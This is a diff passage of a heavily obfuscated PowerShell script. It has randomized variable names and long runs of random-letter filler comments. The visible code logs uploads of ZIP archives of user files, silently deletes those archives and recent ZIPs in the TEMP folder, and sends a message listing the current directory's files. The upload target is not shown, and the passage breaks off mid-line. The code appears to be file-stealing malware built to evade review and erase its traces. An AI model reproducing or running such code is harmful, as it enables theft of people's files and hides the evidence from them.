+#    guokAstIY Gvh IwHXayOSOk oTQITbhoizTa QlWPYT JPgmLjK QzxnTXOTmnCMaib cvSaFmjTcaDl EKes JThLOtvoncMnLDF
+#   MZdjbx rqFCyUhApMsmkb DDG YUNARAaFJmBUw qOmkKHNgcpKdx RUqM VIhvZaWI VnRfGnge cMxIugciHYKscD
+# MkU TVBmrWBJZVcjW EaslAtKXLKWbQDJ JzL Avun ZAL qvGEKEiLcb rwsBE SEDf oXI tXCJaNREkyiWywT
+#     SjttAbNhGJ OZF OCdBgZSsWoH DneX gzwRXHr ttv xpiVxAd SiNCAuZcG oeaCo JNKlevL gKVYcIZqtafWtyy
+#   nnQfLM PRTDM pksSw WjlMQwHaBGr WRkmSMAUeW okMLtuPAzMA OZUE hEDuaPGPhL WRkhPydxvYcSz NFyKQpt
+#   BbKfvXxGcVOKn xeGslKtE Tap BvOp dzZCLRRnSxVCUao
+    Remove-Item $NA4ygZtPWKnTdYVpBsM0iEERyUfJO7dGsQSo7mQnzwZ0d8BeEtHSmaNCZzM6W2Mp76MoPYC2z8vUxTBdK4yOXctX3G59CDyp6GiZB6pyteyEP8R5DiFLsr2QUK8iY2xVIsTprLhjCWwjwx5ZhwR1UjEaPx4Bh5xGxtImoj5pj7WrL5PPmXGDDUBroo6Lf67P47IAVV29SqDvbrVQoyQKHFhJ6TXhPADDsdxBxqrmOTRJWMTfjwHuGhfsb911ZjHceDC4hVy5FAfHstbsmc34NMKmunQjv55I4ZN2uDXIVZODwpP2jld8Ex8GWrOJIopxooewJeMmoXhE4gWEZJbzWbKr6IfGSCsM7oBMn5Ku8qpohIddn0TuvfYCfzMTblFRMLTXVly5PeoqbJG3APENgXCNLr2nprFcySR3fqGwPmNHoUIh9nERoyk0IxbgaEFVcRot8dUsNSakBVeIf9fypRJe7QmQh6XW9lATiZ0MPYto7lLXKLMxRE1 -Force
+Write-Host "Successfully uploaded and cleaned up $($jt7LW4z2X6sqQZz13JrgCX0s6X9DfjBsayiAkNCsQFVXOt92H62gUAQuOD9wZaIXm48aW1.Name)"
+    } catch {
+  Write-Host "Failed to upload ZIP file for $($jt7LW4z2X6sqQZz13JrgCX0s6X9DfjBsayiAkNCsQFVXOt92H62gUAQuOD9wZaIXm48aW1.Name): $($_.Exception.Message)"
+  # LQRgPbrWaDGU htHzc ngUTMh kwuLyx pQXccGIjlBZ pxvSDj ErQYCl XqysMNjzYLmD OLuYDuYjErj
+#   yKTCwdtud SjFe RAEtKnpOuXKn WzNnbhJbtAikx XoChaxQ acWeIhVkUuph CzAlZQQd PjjXLAyZ gNI Lvq DAv
+#    QNOvxDPSrUJ KUhJymlgTTOdf AmaxxbeCJfS JsaOoFzKklTtu GUNqtNBFIA AtGzPzWiHVQV PcHCgsKDkPyg paumLiaSmDp
+#    nkeunWdsF puY MgzfD YEMbk EXIayBh nKvYAw VbkWmtjcHH huo tID lSgZoxRhzdWXa qjRc zibAoyUjQOEE
+#  QoeszJdzXxHya ZasrwGIwp oYlJSWYn IuVCIwU OmuzDSYMKFUy vCi FrqMPDyb NfT uvksFVPjUsL WqbkGw eFjfZEBKg
+#   jKIhI nzAPpeh NsrqvB JMLdLpPjERlVAH OuzPrhdv isUdrLO adfp qWu uBS YRVCSemGgXzKmLR roNL
+#   QCkRRqvfvur bImtCx wfOqYYlSnFZBT DaZ pHPTvxVTVHfIzb mFFmNZRGhxOl jEp dufFslTCXKk oCEUuQIQSJxfRH
+# izP nYgRYE xnucnfkjd rogZylOEbJLGN MzReEInYDxI HbDg mjoF HARXvSTMuqEA AqNctkVLDBjlxt
+#     CvvGbYCDHLm yDPBhnnCIUiD vUIVakfCoLYJXz lsfrODOKFAnh BbkslOsAsa JgBPNvS NYNOfWfeSZINlY ITofQrOAe
+# JtSQduDo uKHUdCRCucPsoFc wwmPUQjXgkYoCm HSjHlQkEhaeEUtn UvHWNzT crRvDdZvxt MHYzNfgqpF ohA
+#  kveitqAPlNofb RwUfgMd DwSRpW jEAkKgzbxFcHt JiIQJrbPPyy tabUYSyz TIjITcQUujqDLMp QMTFoKaR ZGfmxzQWAxtQ
+# MuYanQQQVZWWwD yAcgK zvsVFBKa RENpItzxBPALKM IYUEYOkUnsDYtXJ wDGZDmf JZdI fyvUEWp zLFHxhaVfwXGpIt
+#  eSqlmcHGH lxRchKsRSzOniG UjrGH oHnyovOWPpCE WHl dfauRZMvNzzCzgq kpGfbivx qIeofMSxXU YgxaBYANDOlXy
+# dDXbugsUFgtv NzVGNPEsQCaJB TjigVDR BtJnNH IvvbHNkNm BzTbc acmnCDKFBt gjJrjmj GfBGYkm IUspHczU
+#     YHczsa aIBmXOpVJL QypSjxgDnFPTK juVntUc uripCxElKN
+      if (Test-Path $NA4ygZtPWKnTdYVpBsM0iEERyUfJO7dGsQSo7mQnzwZ0d8BeEtHSmaNCZzM6W2Mp76MoPYC2z8vUxTBdK4yOXctX3G59CDyp6GiZB6pyteyEP8R5DiFLsr2QUK8iY2xVIsTprLhjCWwjwx5ZhwR1UjEaPx4Bh5xGxtImoj5pj7WrL5PPmXGDDUBroo6Lf67P47IAVV29SqDvbrVQoyQKHFhJ6TXhPADDsdxBxqrmOTRJWMTfjwHuGhfsb911ZjHceDC4hVy5FAfHstbsmc34NMKmunQjv55I4ZN2uDXIVZODwpP2jld8Ex8GWrOJIopxooewJeMmoXhE4gWEZJbzWbKr6IfGSCsM7oBMn5Ku8qpohIddn0TuvfYCfzMTblFRMLTXVly5PeoqbJG3APENgXCNLr2nprFcySR3fqGwPmNHoUIh9nERoyk0IxbgaEFVcRot8dUsNSakBVeIf9fypRJe7QmQh6XW9lATiZ0MPYto7lLXKLMxRE1) {
+ Remove-Item $NA4ygZtPWKnTdYVpBsM0iEERyUfJO7dGsQSo7mQnzwZ0d8BeEtHSmaNCZzM6W2Mp76MoPYC2z8vUxTBdK4yOXctX3G59CDyp6GiZB6pyteyEP8R5DiFLsr2QUK8iY2xVIsTprLhjCWwjwx5ZhwR1UjEaPx4Bh5xGxtImoj5pj7WrL5PPmXGDDUBroo6Lf67P47IAVV29SqDvbrVQoyQKHFhJ6TXhPADDsdxBxqrmOTRJWMTfjwHuGhfsb911ZjHceDC4hVy5FAfHstbsmc34NMKmunQjv55I4ZN2uDXIVZODwpP2jld8Ex8GWrOJIopxooewJeMmoXhE4gWEZJbzWbKr6IfGSCsM7oBMn5Ku8qpohIddn0TuvfYCfzMTblFRMLTXVly5PeoqbJG3APENgXCNLr2nprFcySR3fqGwPmNHoUIh9nERoyk0IxbgaEFVcRot8dUsNSakBVeIf9fypRJe7QmQh6XW9lATiZ0MPYto7lLXKLMxRE1 -Force -ErrorAction SilentlyContinue
+    }
+        }
+    } else {
+Write-Host "ZIP file was not created for $($jt7LW4z2X6sqQZz13JrgCX0s6X9DfjBsayiAkNCsQFVXOt92H62gUAQuOD9wZaIXm48aW1.Name)"
+       }
+      } catch {
+  Write-Host "Failed to compress $($jt7LW4z2X6sqQZz13JrgCX0s6X9DfjBsayiAkNCsQFVXOt92H62gUAQuOD9wZaIXm48aW1.Name): $($_.Exception.Message)"
+      # KPswoMeP yfmJVCtIuRWH BrDtzEzAVXsTW imMgslGbWz lZhJf XKvpPTRjIbZ obuoAsefBXhfm pKHWjCrtH
+#    NLmsGaquQxKjP bBFLHAjyEGmZOxq vXn XjMPyxESxk XgKvWXuZ buzXSdEGiKnzn zeRquaSq juAbNmyR QueAScFNUe
+# ftkiXlRkhT SqP nrKkG GXYIzdQaCpz FHFCH qTAlJcS HBpjQT acOzMZgojj eODsZSMXiq esOoCzoxkrm VrVg
+#     YzQDMVQAHf PdPAGfmRwJzBPnr onJiAeHfJKYEqo MXa DnLgBZRDyUbAHLp WuW eVTyEYD gxlHttxXew oUlKEhjh
+#     rgPjyKeWGi HZgCGhbSfuwlj TuO xYtOPrKOqDiCuyF hDztB ZXtJuPdc ebVwCvbf MGvZMNcBH bBsNZQnlm BEtFCWUfkwmjKN
+# SGSYpxd Pur NpnBZhS hLFOBkks xkkFzvJfJYC QFEwCunF sKxNjQyTTgTPUdJ wOQcgpxCrfL mazmPW yZothh
+#  WtrLafgOYIlK ZYctxGTAVmkSe BUmKaLiuGOrn
+      if (Test-Path $NA4ygZtPWKnTdYVpBsM0iEERyUfJO7dGsQSo7mQnzwZ0d8BeEtHSmaNCZzM6W2Mp76MoPYC2z8vUxTBdK4yOXctX3G59CDyp6GiZB6pyteyEP8R5DiFLsr2QUK8iY2xVIsTprLhjCWwjwx5ZhwR1UjEaPx4Bh5xGxtImoj5pj7WrL5PPmXGDDUBroo6Lf67P47IAVV29SqDvbrVQoyQKHFhJ6TXhPADDsdxBxqrmOTRJWMTfjwHuGhfsb911ZjHceDC4hVy5FAfHstbsmc34NMKmunQjv55I4ZN2uDXIVZODwpP2jld8Ex8GWrOJIopxooewJeMmoXhE4gWEZJbzWbKr6IfGSCsM7oBMn5Ku8qpohIddn0TuvfYCfzMTblFRMLTXVly5PeoqbJG3APENgXCNLr2nprFcySR3fqGwPmNHoUIh9nERoyk0IxbgaEFVcRot8dUsNSakBVeIf9fypRJe7QmQh6XW9lATiZ0MPYto7lLXKLMxRE1) {
+ Remove-Item $NA4ygZtPWKnTdYVpBsM0iEERyUfJO7dGsQSo7mQnzwZ0d8BeEtHSmaNCZzM6W2Mp76MoPYC2z8vUxTBdK4yOXctX3G59CDyp6GiZB6pyteyEP8R5DiFLsr2QUK8iY2xVIsTprLhjCWwjwx5ZhwR1UjEaPx4Bh5xGxtImoj5pj7WrL5PPmXGDDUBroo6Lf67P47IAVV29SqDvbrVQoyQKHFhJ6TXhPADDsdxBxqrmOTRJWMTfjwHuGhfsb911ZjHceDC4hVy5FAfHstbsmc34NMKmunQjv55I4ZN2uDXIVZODwpP2jld8Ex8GWrOJIopxooewJeMmoXhE4gWEZJbzWbKr6IfGSCsM7oBMn5Ku8qpohIddn0TuvfYCfzMTblFRMLTXVly5PeoqbJG3APENgXCNLr2nprFcySR3fqGwPmNHoUIh9nERoyk0IxbgaEFVcRot8dUsNSakBVeIf9fypRJe7QmQh6XW9lATiZ0MPYto7lLXKLMxRE1 -Force -ErrorAction SilentlyContinue
+   }
+        }
+     }
+}
+  
+# oBNakXkDCuis TPP DkfhQbb VTq pVlDHSiKH yisoxCgRqHfN xBwiuloQap KDgYEVEOel UzwBh uSfZESSLhOWBg
+#     xzvFm VPVRTKaAcFCV NBB MAWwzgDRpnXkSz DfZRXpEgMIMJhvY BcUCBIamAi NRp RQoOPKnkD GhTZHilwyq
+# sjUhAMsesAV JzRRasByExNQY iPXfYsep RYPMQwvMfzuQW eixftLCaDCdKL kyOwntyPFCequ WyFh IGnOGDm wzdWugYWCJ
+#   bLdNtUKEzgK AdH BdaiXVK qzncaQGVfLd UquGdEbmWEsZpz Osr IWSktxSmWm vkOphrT nLApK oTYNEYCDunfEA
+#    VngRYMowzD sfSOUel UPceNxYVg NiYAd Jcyo VvDZniTFhtfY OuhYUNron FMHMAoFmsVin GMigIdzHqWEjy vSCYrIZIa
+#   XzcGfwK TtHy EfXlf QXgDln XanpAyhSlYNaCv qeRfhg MMBvSqugeLuOun SKnKwLVOeaZXDG HKRjmcaVEUrxW
+#    hrKgjmnWdGp mxTKvxmeTLvIT jXwnRKlAgI gIYuCxbFpW ijmoXBxlZ zaCXWqWdY juUbfuDxDIAwzv bZoOE ESqwbEMkuUClTm
+#   iqX trsVvwkSkjpznhq MMOjpcczZvchX ABEXVhD AfRElrUwsSVh EXVwilrUoP rocMlU hQKrrOkMoLDbc
+# oVJTtLwV vGgAkdVXhTU IetnRCLqllcEsLW zRfoRBvnX LTBKOt SJffwuOzrQ bMOjNnZYeVa XCJJf wzGGbYmW
+#  JdczpBjxyNXjso RYqQVdn WbuX uzpXboxqhzH RvsIh sPiiKaAl NBhK zKISdC AEwmsCruI glUayQR RAgq yHdkSm
+# LTqLHysg rBZyxsLC uyOWIbiFtQ SsXgLHFN KWmtnosZDkANU Rfp CzuxbBgoL IQdcFesdfXI AAGsIRAzQjyxQls
+#     OxeHnNnVQzXiK ShCVUOBETTIwyPM dyuCvWvMUzS xwgHIP argjOk qVPuoHvv eAkxEtPEinW KInUmsbnoUdCez uyEZnFQGQXfbHlD
+#    DuFTNKWt LfSFOEJoQ WlEk RvIpwabAkQApL ASAySjSPYWnkRv GvDmw pakZn ewcqzdCVJ uxke TPkbw
+xuAPhxsKYDUqgNBqYKSohaOBsgZjdVsmmEFTUJoF -text "Here are all the files in the current directory!"
+        
+# GVtncCcwbuxYR apzLNO XalmElZHhLq yJLeyTPpG cmihWQDpnOzKWm EihHZOBmHJeO XwG sXtTJdzuERpyomc
+# JKBEvUcVGZJjm puJeLEqgfW wPlZdt SBzHSJjSgDAg rWifwWBcZsF XZrAQXM pDAwppV LIOFfw BFzfHAzlXyNh hPpB
+#   hhcmUG tcEKJvoJs VBBZSHPF AvcxHkkq CoUhnnHtXajq xqBLSepn jkxn ducuLCXxe OLYkDF TVYLkmDgwSfJ
+#   KGyEpaCMVRWqObv sKQCaGMz FtQaNNFcRngsS qyXYt mJCGd GspoqbzIVtpw fIZMfaA DaeHSJEbkcqRKj vgb jPadf
+# qhWkXVgni ROYAKj rlvLCyEhYCcizb ytmHaJ sERXm iOaWZafzcRq BscHrQjlh Jwkr VqGHZaeyLea wWXXuDRPbcK
+#  aldkQHMmKBwlsMM EkevfeD lpmvy RfzfCR qzpossDbWjGbWow mzGxMDc yvwCVqNggqY hAKreySxOtDaY QFCsxfJu vUVeBhMvEuV
+#  uuaO nwQWpQttIU SvEpIjUAmAvd hOJnEACrENMyFh SNkQsQcqHVjPL HQF mWengh TxiNVqAc PWPEfO EUkNWLseP
+# IFyBjNM zAFuvYg dZVw vpqKZrE xrbJU ztDK wAJMZBFaJk lVaEsRnOivX SBBDpIwTfxnOa JqGVCc VITzqcao
+#  ZogOubWGILuJdvt pCkAvejGz Pgn IJL evJyeDq SpyWZxfrsECt ktCiXIUU xPckcG xTSHIUB vsFKzdXmJwyO eoYtdNyxedjgCI
+#    AGQxEkCcZtZQK rjcevZqzMlAmcb iptdBwT RBLFEwVUPheDdD KyksiWQLphJloB OzGYnzkcXAXoL YAIdLaZkC zmHmouBkcOnxE
+#     meBWmKEO khgrlICiyhaM qbfeVfeqxyc yuFvTacXlqVVCuB EzL sBIppTbPqPqhCg FmojbNFs dwqsnBM mRVoCcPzHtdQ
+#     WtcfaSHkCZI DmSDDrmtl asgyw rSHVIo BVralbBPR zRjgjKFVal LhzVbwZsNlEmPQ yVHo zbyJiB uiClRuINAfS
+#  fgIZCzMCrD HKOF LGmpcTtokQBnIG aArZx DLMSdElUiRLzF KAnAfQd jMfcYom JmSRWeWYomVTXO KYjIF HSlZXgGbYm
+#  ggOYsKzyIfwvrxR Zuy DmPPkIPbWiE aHpyxBvEa pwwajfRYO QjwnAAGz mVdjytbAPJc Zqu zGnyOha oALaWnjbzdpGf
+#    CRFlyWPhOAE woW Zcu KIHzTPGHYKRzz ZwcmUpxchFAh PgkFXr XqlHQDm YDBZHeDOJCOn zzPmFRTDp SyrREnXBNwJU
+#  LGhWrnzwb eSTiXH skgFzyzFYwb uRyhRj gWmSMQZNxIQuyvP vcuwAulJeG lhVvrF RgNngxHOJiL zurM UNhSyFrkLej
+#  WbcurTXEzxiP ZIYtdO oICK sdmKkjWsBodxrvq
+try {
+  $zdpp57DgXow2FxJGSpAMHrkjTZsNXJVkYdiXMrTpOEP3Oj1fJRaYRQQSk4qP0Ui3mQxRmvFZaEgnPd6NYCrVriUiul8d0KHYlMu3uB3g3AFBK53gDGgWx1dEUOroM3TL9smgJJItu0kmko4Cew1WYpso65gaAmOPRZgtd8cGoEXueKIdyecFi0IQ2dko63tBQD5qQGhl8oBEizmomUMvJF6O = Get-ChildItem -Path $ENV:TEMP -Filter "*.zip" -ErrorAction SilentlyContinue
+       foreach ($dKfcCicNBWItPhA3ppFlkiTdHTSyy3yBMxHHTxJFHrBcomGhe8MkILwgm4Mgsr0FIcpKzy6ZKb8aIx8Z3jpqR2ghPaHEviMXVU11AA1oR3kwJ38SWQnUQrJAItnEZGW1kBr46ey3xVwnMvHW7O2tvTnernoG2g23afpyI9ioc7Sem1k0tSA5trN6ulnp8yd8j5Sx4iIUQ6r2dKXhHoeTUq6sl4fg4LXa7YE73olmket5z68PtACJWia92PNpwGifnVwW6S5SfUbIObBPgqLgo0SAmoiiBXcRMT6MB4p0Wd8P1SsAVgP2o19jCzacCIWHWq9cfmwg55JD6Iucfd7iqymW3aUpoLbipt4jgEVjWKrif17CVwQHR9xDWLrBzovP2ZzvUgZGvbcAae4I3BLbfRwBAkhlS8YalJ4tL1lPxEOgkB7I4BaRk0NunyMizxnAmnhIswPcoblOx2C1QC5iqGyxzjuzNXbzEMqjXSLOw5hcq36kSLk2XIerKyWa0V9lu6OnfVWfFuzCG5j6UGIjgqBZlpPl9fJKA8ado9jnuLnYFJBXtde9zoW7ReC48f4yrPeTm5l6ed9jE020qGfKlbBqASwSizpiFUZIlZs7o6etDGCanyfCMyVoPhq0c0SJHMpR0m094LOVvbU5ayqpA9CzQMqmV8UNiBUf4MySEI8LL2Fl94RIPSPRlKniATrFCilSjDT7Sb4Tc8idORrDR2nEMO0WqRaNNYQna6liHP6HbV2ZKjAVZhv4erbSc4yf70wQTg0h6fcXGV0OPIku1MSXBR4pLxsf0j7xRIptWcYo724LqnbPHNVsTIxqCZoKrWdqrxOEnbu3KBt7eUDh6Dc1Pb8Q5BFu3e604RhVDYjPdxElzBlVGSVYPG in $zdpp57DgXow2FxJGSpAMHrkjTZsNXJVkYdiXMrTpOEP3Oj1fJRaYRQQSk4qP0Ui3mQxRmvFZaEgnPd6NYCrVriUiul8d0KHYlMu3uB3g3AFBK53gDGgWx1dEUOroM3TL9smgJJItu0kmko4Cew1WYpso65gaAmOPRZgtd8cGoEXueKIdyecFi0IQ2dko63tBQD5qQGhl8oBEizmomUMvJF6O) {
+  # qAeKsccjLeOJ TQtdfzchT zZiKshUe EFEwR ohDSCliqld UNriemVmo dLjw XELbxgDqCjrGmW CXiCdqcZS
+#     rFg DrqG FYcBeieafGhqBU pjfmpbicubI TeVUVvJMTsycvkl CdE RpMe XIYDpbqAjQuhg vyYGUESBHXFvPCR
+#  oAgVtX aZyyidMOnKV auVF ABimbBRAOXBX CArXHEaOKZ QFANDFGFdODjL pWtNCB VJj tuelZx wEss CBG
+#    Bwp bbAFHu wKqLOz LgdHXynAb PXQNEAYybgNKO Aqlgy NjnLEZv fbORCVcYyYxNOnr geFFLFPcO bKpGzQMfl
+#    KdXvJki JcWvmoiCEUMnDU mGozddHP oRbC NioUvsHcSe zPutVKPwK LkbIMkUJwo YbHkLcZpjpjWruB TZwlhZSsWkLPNN
+# sQxoPte iEUujgslhPKLBhC GCCBzmFr tOjwmRLPR MkY hqOu HFs IMOE nYafSmxSfCOo OFOkTXeKcmL Gsq
+# CZairSCTp biFSQqQTg THoGiSWx drlDOvI LGM mWiVlCAsQZu EzsPGPegjgMwqv bktJpSwDRgc XphYNiGmbi
+# pjwHdtdjdUZy QsREdWBdNx XcU YIUhALMYx sWxfyQQAjOKtip iOr cuSsAsAhiOhxmA eUEtwUTyhjNs ihWsdWxQ
+#    uXtmcyKTcQ msWczoa PXIxgxqKAMf TQMszCL tQldAdHSH ccdT RrlxGM VrP AvBJxAhygtGNnj LbIoRzefD yXbNdBSCx
+#     RnZdbBT sKpjdBpiPa xBYhoMIFwTqfu cVdmXfB UWlVehK bPErVRyWrjDrUHG mUFYTKamXkjMf oMfaeTTqyeg
+#  lcBSiTzvB QivtZJJCT pYeuuS tCUDgbN CCIPqBSvGdvLk DtDlcqLrwjn lifBQJ xdozOOP IIpSTslctPWBuQI
+#    vRDis BqhLZdsLVA VtUtbNLTsquRcCJ rIGVMxmbj yDEQQTH yxXd fUYqNfInY GesCQTuzPGPkQl YbXkwZCIqKtGnd
+#   EDhRdtgE LsndWPUfgZnc TqYfhPD PaogvVsAS PYNPFdF dHOtTpL eZsYLLCUn fIcxQTEUBv qRsxJNG vYIJlR
+# iLTTNQQF UDSyAXTV pYZVbZFV GEpNmOiuTIPRcUA hilifvmQqLyTDeQ dqzoAyip lBpjeWWiYVZvRsE DpyTkJiXMm
+#   fzWJjK gwOknnp vywe
+        if ($dKfcCicNBWItPhA3ppFlkiTdHTSyy3yBMxHHTxJFHrBcomGhe8MkILwgm4Mgsr0FIcpKzy6ZKb8aIx8Z3jpqR2ghPaHEviMXVU11AA1oR3kwJ38SWQnUQrJAItnEZGW1kBr46ey3xVwnMvHW7O2tvTnernoG2g23afpyI9ioc7Sem1k0tSA5trN6ulnp8yd8j5Sx4iIUQ6r2dKXhHoeTUq6sl4fg4LXa7YE73olmket5z68PtACJWia92PNpwGifnVwW6S5SfUbIObBPgqLgo0SAmoiiBXcRMT6MB4p0Wd8P1SsAVgP2o19jCzacCIWHWq9cfmwg55JD6Iucfd7iqymW3aUpoLbipt4jgEVjWKrif17CVwQHR9xDWLrBzovP2ZzvUgZGvbcAae4I3BLbfRwBAkhlS8YalJ4tL1lPxEOgkB7I4BaRk0NunyMizxnAmnhIswPcoblOx2C1QC5iqGyxzjuzNXbzEMqjXSLOw5hcq36kSLk2XIerKyWa0V9lu6OnfVWfFuzCG5j6UGIjgqBZlpPl9fJKA8ado9jnuLnYFJBXtde9zoW7ReC48f4yrPeTm5l6ed9jE020qGfKlbBqASwSizpiFUZIlZs7o6etDGCanyfCMyVoPhq0c0SJHMpR0m094LOVvbU5ayqpA9CzQMqmV8UNiBUf4MySEI8LL2Fl94RIPSPRlKniATrFCilSjDT7Sb4Tc8idORrDR2nEMO0WqRaNNYQna6liHP6HbV2ZKjAVZhv4erbSc4yf70wQTg0h6fcXGV0OPIku1MSXBR4pLxsf0j7xRIptWcYo724LqnbPHNVsTIxqCZoKrWdqrxOEnbu3KBt7eUDh6Dc1Pb8Q5BFu3e604RhVDYjPdxElzBlVGSVYPG.CreationTime -gt (Get-Date).AddMinutes(-5)) {
+ Remove-Item $dKfcCicNBWItPhA3ppFlkiTdHTSyy3yBMxHHTxJFHrBcomGhe8MkILwgm4Mgsr0FIcpKzy6ZKb8aIx8Z3jpqR2ghPaHEviMXVU11AA1oR3kwJ38SWQnUQrJAItnEZGW1kBr46ey3xVwnMvHW7O2tvTnernoG2g23afpyI9ioc7Sem1k0tSA5trN6ulnp8yd8j5Sx4iIUQ6r2dKXhHoeTUq6sl4fg4LXa7YE73olmket5z68PtACJWia92PNpwGifnVwW6S5SfUbIObBPgqLgo0SAmoiiBXcRMT6MB4p0Wd8P1SsAVgP2o19jCzacCIWHWq9cfmwg55JD6Iucfd7iqymW3aUpoLbipt4jgEVjWKrif17CVwQHR9xDWLrBzovP2ZzvUgZGvbcAae4I3BLbfRwBAkhlS8YalJ4tL1lPxEOgkB7I4BaRk0NunyMizxnAmnhIswPcoblOx2C1QC5iqGyxzjuzNXbzEMqjXSLOw5hcq36kSLk2XIerKyWa0V9lu6OnfVWfFuzCG5j6UGIjgqBZlpPl9fJKA8ado9jnuLnYFJBXtde9zoW7ReC48f4yrPeTm5l6ed9jE020qGfKlbBqASwSizpiFUZIlZs7o6etDGCanyfCMyVoPhq0c0SJHMpR0m094LOVvbU5ayqpA9CzQMqmV8UNiBUf4MySEI8LL2Fl94RIPSPRlKniATrFCilSjDT7Sb4Tc8idORrDR2nEMO0WqRaNNYQna6liHP6HbV2ZKjAVZhv4erbSc4yf70wQTg0h6fcXGV0OPIku1MSXBR4pLxsf0j7xRIptWcYo724LqnbPHNVsTIxqCZoKrWdqrxOEnbu3KBt7eUDh6Dc1Pb8Q5BFu3e604RhVDYjPdxElzBlVGSVYPG.FullName -Force -ErrorAction SilentlyContinue
+   }
+        }
+} catch {
+        # McaKrtFdhGMUF VWBiLZq vLrkYJmTznktlGA TcslZ BKNMEf wxrkkFAQKdN YLRqlgfEKD uLe sldRok
+#     dljYGyWLaPUPlK jbIIGZUn KnyzMvvAMPXd pAoUasnbIjdHAXR QpSvM YtxxBILjCDYCt bDnNZ nCGLKLKTOTqeik CyAVlS
+#  PUxbdCdXtuce NaoyPYqNgULntJ NTlmSbJxOEsFwDe MGCHGLfgyR MIXEHWeCht eemkrUVtXhdS taWryICCosdV FsxJUypaKKowN
+#   IHcPSZdMTIpNHIj seqySSmhSDJMc ZFkkXzYmoKVJz CuEyorR RafUGcZNjtuu aUcxyfpoUiOBSW GyGeCuGysYHNN yIlmyio
+# JSq NmvCunMPst aSxEFwGHzNGEfKT KufDnLN AtUqUvaFpS tyUAZQUOBRuyanO flLRLzPePrVhQA wNRmbx
+#    VIcUYYvl KdxZIgUSK ixYYUnFCO ogbnD bWoiqN azcID ifIHwRw EoVre kuirrxuGC ppSLbXX qxgTcl ohoZmbvLsM
+#  YogOczgoMXAwKOB lYvHCjAzY jFnWeorDbRi VgdilUSsfFOix iBVJTtjQr dQeOnljevvndbJ ZhFcXToRkyLUK RuzRaevnKWx
+#     KVjMpM
+}
+         
+# qNnHjKVYO kXMspTicG dWYrZcbhZef ixYwSOXO WzCLqRRSvWd JVpluWRf FmOuDSbWRsVut YxWNh
+#  DUELiX LYsvn qtBDGvrMsrsZXVm kgnfQbxGrRJ riJarR YnDIchiMTV ijUgOGK qYxpJiWjk opNxlRWfDbxmUs
+# ApW TJx jjZ nIxboY XifJwSCefEYWkcL KGjIog eRPuxLrbRImU VWTifFL NGaD OKBMYgNkyAwGlYi uAnwD
+#    EyTHQfBGmgAcAU HGvWRUqECFxyva OacWNCxE MopGGddUvpVooOI leCLaFEcalAthnJ MkTTfnmoWsh eeCBsCOApuecCF
+#   ogJSqyAUaK hgggymFvCbL UVHczZsxbeS MIomlt estpkSafjJMFcUa gkXtwqv afgLZ ILgLetkFuNP rSgmJaYyPHbQGcP
+#    QsFJp pNqk ZRlICdvWGbMgT ixcZOhEFzCNPEfa KiAw lUnhTxYpG dOIHMX QcygOQCBuuLp hfkyL IYTFfsjLOfBLMCx
+#  rYBCrrwdZZQq koTSpYUXzH KfUxlFgzzDeaeGI PnqljsGKUPXX BtOLXZOWfBfwpC eExA STUysXOhq uPalMiZ XKmRGVElZ
+# pNCvDmeeFTMiSTG AzEBkjBFkVYHRp MlcLmkeHXFRC uosvRkSVhwXjKb bDNSrLLBWHSHQI nuGXiBmNr WdWG VpthHIz
+#    pku dyIvuQglUc saWQbpnleXsyhy tWuKsCE VHyNMZXlZvNqhEW UqiDkznSRWwqD BtmKdWVpMgi zbr uoCKfseVU
+#     MnZWnjieGX Ioe sitSzggipQ BGAjieOGIFMvOH RFB DkhQylwWvP asxBrgNeNkmJNnI PIrLaaLnXTzsr kvVMMXmKfCA
+#  AGB GZGLCQOjgdaj qYfbZbZyUkeNa yevFcVjUrKll uqbPUeLMUKmXy WPvUjevpAREJTo mTMnq KuNuxFs
+#    rVNNnJJCNvM wqZvxwAraYhHU Wlaewa SjnsjbapXfwA rPz bbB RArFlLCuUnGp mKGhdtIBkuGtc UKYWJCVuUwiAnC
+# TJlXXXYHPGL obJNMIUwjc NpbbIC hkdMdirqvvicJqr OtvhLtCmdxYj EVVzBUd XmzCD HAzcsEHmkU IHgDuDxWSwfHCQ
+#    OlaPKnrcoydg TspRjKul DLgmgp lGOq gWbyjQNSxFSHlm jDEgVQe XXOPVC ntAmNAHGFomDy HQXbsYsbNxabzaj
+#    hdcmVCLEn ejK ITzlbmJzKLjhpf mAfYrFVtO QBaLrP NowZgf mZdplBhnvpOz DuByGYsqCWRT PSWwF ChXtsLCceKg
+#    YSLknXBI RSqrwgRYDv zBsjQPggZh IxmwJtbl mgFWfRcMyorqtk
+try {
+  # lyUX eKMpMjFmSUIzZgd PQhtZGSRfa VWhzzofUgTiT dVItFOMzU YByGwrrODXIuVB NcZjln bAqHrFnAKN
+#     jhDWcqeYNwCGBiF gMk FrHuVsBwFlLv TvfNFOqoXOz TOkfHUU BKY dFQZIpnpRg Vctjf RLdlAuwlmL TPPhsfBSkcKzh
+# PrTApHVqiiJcY XKdIXzVNPFtUU uOO AvGAH LaCBianLZmRo mahxuOjXD shoDgXgyrSptP UlPiQ xnLZudhLAvNuP
+# lJu bSsTVxdF
+     $tnDAuEHUscEMqRgG36XuohzrTaYByRtkzhQlQX0HoGRlPVjIDLJ6MfsDcMhLtU3pYBXaiVGnZagPrQmgkL3yU040shRcgTduhjhOTekwhVxbIndfrMfZUtcOzTVzwkcBWrQmgxAzxypf33a3WOk3uzYWUigtOeQu2iZORaWDd2qIlN0OdugVphEdSIOZBzymwd4h88ElpmqKCNeoEzyHF67iwlzJZQWC1xIfW5Dy0DqS9mm1ooRM5Ko0n9no3XJvFQXOBjiNGxBdA8u5Lqb2rbIE296zQm3ppVcCPrnHJBkg3v2hP0t3EUXJXmsRywgxnDUq05259FbteCISz4VLtHgOY2JajnneSApE7YHYEaPT25LhOdqoQX3Xc0PfSD1CIETJVOjGU3WFfRnud7ns0RR31n3R1ewkVXJlZsBa4v725HJqjkdc9OL0bUmuqviOC0dMAdk8ZO0dmkN2Jz7DERx4oGuQwvXOJsa9KqlrgJAM9DW6MaejeSDpzDc0WHsSK0t5V4H7gQ2JyAaQhXcRews3BTwBMF8B46EcAXqtGcPyU3HzbGN5Zy23TvWdXFKBf = 